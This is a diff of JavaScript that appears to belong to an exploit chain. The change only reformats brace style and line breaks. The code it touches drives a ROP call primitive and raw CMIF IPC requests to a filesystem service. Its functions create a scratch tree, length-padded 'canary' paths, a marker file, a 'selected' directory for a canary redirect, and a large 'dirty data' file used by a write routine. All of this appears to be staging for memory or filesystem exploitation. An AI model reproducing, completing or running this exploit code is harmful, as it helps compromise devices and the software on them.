@@ -8,8 +8,12 @@ function normalizedPath(prefix, length) {
     var text = prefix;
     while (text.length < length) {
         var remaining = length - text.length;
-        if (remaining === 1) { text += "A"; }
-        else { text += "/" + "A".repeat(Math.min(32, remaining - 1)); }
+
+        if (remaining === 1) {
+            text += "A";
+        } else {
+            text += "/" + "A".repeat(Math.min(32, remaining - 1));
+        }
     }
     return text;
 }
@@ -34,8 +38,7 @@ function createScratchTree(handle, config) {
     var salt = (Number(call_rop(F_Tick) & 0xFFFFFFn)).toString(16);
     var canaryPath = normalizedPath(
         config.scratchDir + "/" + salt + "_canary", canaryLen);
-    logs.push("canary path length=" + canaryPath.length +
-        " (target " + canaryLen + ")");
+    logs.push("canary path length=" + canaryPath.length + " (target " + canaryLen + ")");
 
     // Root directory
     var rootRc = ipcCreateDirectory(handle, config.scratchDir);
@@ -46,19 +49,20 @@ function createScratchTree(handle, config) {
     for (var i = 2; i < parts.length; i++) {
         var path = "/" + parts.slice(0, i).join("/");
         var rc = ipcCreateDirectory(handle, path);
-        if (rc === 0 || (rc & 0x3FFFFF) === 0x402) mkOk++;
-        else {
+
+        if (rc === 0 || (rc & 0x3FFFFF) === 0x402) {
+            mkOk++;
+        } else {
             mkErr++;
-            if (mkSamples.length < 3)
-                mkSamples.push("i=" + i + ",len=" + path.length +
-                    ",rc=0x" + rc.toString(16));
+
+            if (mkSamples.length < 3) {
+                mkSamples.push("i=" + i + ",len=" + path.length + ",rc=0x" + rc.toString(16));
+            }
         }
     }
     var canaryRc = ipcCreateFile(handle, canaryPath, 1);
-    logs.push("canary mkdir=" + mkOk + "/" + (parts.length - 2) +
-        " err=" + mkErr + " root=" + hex32(rootRc) +
-        " errors=[" + mkSamples.join("; ") + "]" +
-        " create=" + hex32(canaryRc));
+    logs.push("canary mkdir=" + mkOk + "/" + (parts.length - 2) + " err=" + mkErr + " root=" + hex32(rootRc) +
+        " errors=[" + mkSamples.join("; ") + "]" + " create=" + hex32(canaryRc));
 
     // Span marker tree
     var spanDirs = [config.scratchDir];
@@ -70,24 +74,24 @@ function createScratchTree(handle, config) {
     var spanOk = 0;
     for (var i = 0; i < spanDirs.length; i++) {
         var rc = ipcCreateDirectory(handle, spanDirs[i]);
-        if (rc === 0 || (rc & 0x3FFFFF) === 0x402) spanOk++;
+
+        if (rc === 0 || (rc & 0x3FFFFF) === 0x402) {
+            spanOk++;
+        }
     }
     var markerPath = running + "/SPAN_MARKER";
     var markerRc = ipcCreateFile(handle, markerPath, 1);
-    logs.push("span mkdir=" + spanOk + "/" + spanDirs.length +
-        " marker=" + hex32(markerRc));
+    logs.push("span mkdir=" + spanOk + "/" + spanDirs.length + " marker=" + hex32(markerRc));
 
     // Selected directory (for positive profile canary redirect)
     var selectedDir = config.scratchDir + "/selected";
     var selRc = ipcCreateDirectory(handle, selectedDir);
-    logs.push("selected=" + hex32(selRc) +
-        " ready=" + (selRc === 0));
+    logs.push("selected=" + hex32(selRc) + " ready=" + (selRc === 0));
 
     // Dirty data file
     var dirtyFilePath = config.scratchDir + "/big8";
     var dfRc = ipcCreateFile(handle, dirtyFilePath, dirtySize);
-    logs.push("dirty file=" + hex32(dfRc) +
-        " size=0x" + dirtySize.toString(16));
+    logs.push("dirty file=" + hex32(dfRc) + " size=0x" + dirtySize.toString(16));
 
     return {
         ok: rootRc === 0 && canaryRc === 0 && markerRc === 0 && dfRc === 0,
@@ -106,7 +110,10 @@ function createScratchTree(handle, config) {
 // writePkt: pre-allocated packet buffer (allocPage(0x2000)).
 function writeDirtyData(handle, dirtyFilePath, dirtyFileSize, writeBuf, writePkt) {
     var writer = ipcOpenFile(handle, dirtyFilePath, 3);
-    if (!writer) return false;
+
+    if (!writer) {
+        return false;
+    }
 
     // Three u64 CMIF inputs (offset, write option, size): 14 raw words,
     // matching packet() in both reference ports.
